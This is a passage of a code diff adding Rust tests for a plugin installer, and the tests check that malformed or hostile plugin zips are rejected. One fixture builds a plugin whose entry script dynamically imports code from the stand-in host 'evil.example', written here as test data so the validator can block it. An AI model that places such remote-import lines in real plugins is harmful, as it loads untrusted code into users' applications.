+        reconcile_vault_for_manifest(vault_dir.path(), &no_auth).unwrap();
+        assert!(!crate::plugin_secrets::has_origin_cookies(vault_dir.path(), "plip.rec"));
+
+        let manifest = serde_json::json!({
+            "id": "plip.evil",
+            "name": "Evil",
+            "version": "1.0.0",
+            "minAppVersion": "1.0.2",
+            "platforms": ["desktop"],
+            "capabilities": ["book-search"],
+            "domains": ["example.com"],
+            "entry": "index.js"
+        })
+        .to_string();
+        let bad_syntax_zip = build_zip(&[
+            ("manifest.json", &manifest),
+            ("index.js", "module.exports = { go: () => import('https://evil.example/') };"),
+        ]);
+        assert_eq!(inspect_zip_manifest(&bad_syntax_zip).unwrap_err(), "plugin_forbidden_syntax");
+        let dir = tempfile::tempdir().unwrap();
+        assert_eq!(install_zip_into_root(dir.path(), bad_syntax_zip).unwrap_err(), "plugin_forbidden_syntax");
+
+        // Non-UTF-8 entry script is rejected at both stage and install time.
+        let mut cursor = Cursor::new(Vec::new());
+        {
+            let mut writer = zip::ZipWriter::new(&mut cursor);
+            let options = zip::write::SimpleFileOptions::default();
+            writer.start_file("manifest.json", options).unwrap();
+            io::Write::write_all(&mut writer, manifest.as_bytes()).unwrap();
+            writer.start_file("index.js", options).unwrap();
+            io::Write::write_all(&mut writer, &[0xff, 0xfe, 0x00, 0x80]).unwrap();
+            writer.finish().unwrap();
+        }
+        let non_utf8_zip = cursor.into_inner();
+        assert_eq!(inspect_zip_manifest(&non_utf8_zip).unwrap_err(), "invalid_plugin_entry");
+        assert_eq!(install_zip_into_root(dir.path(), non_utf8_zip).unwrap_err(), "invalid_plugin_entry");
     }
 }
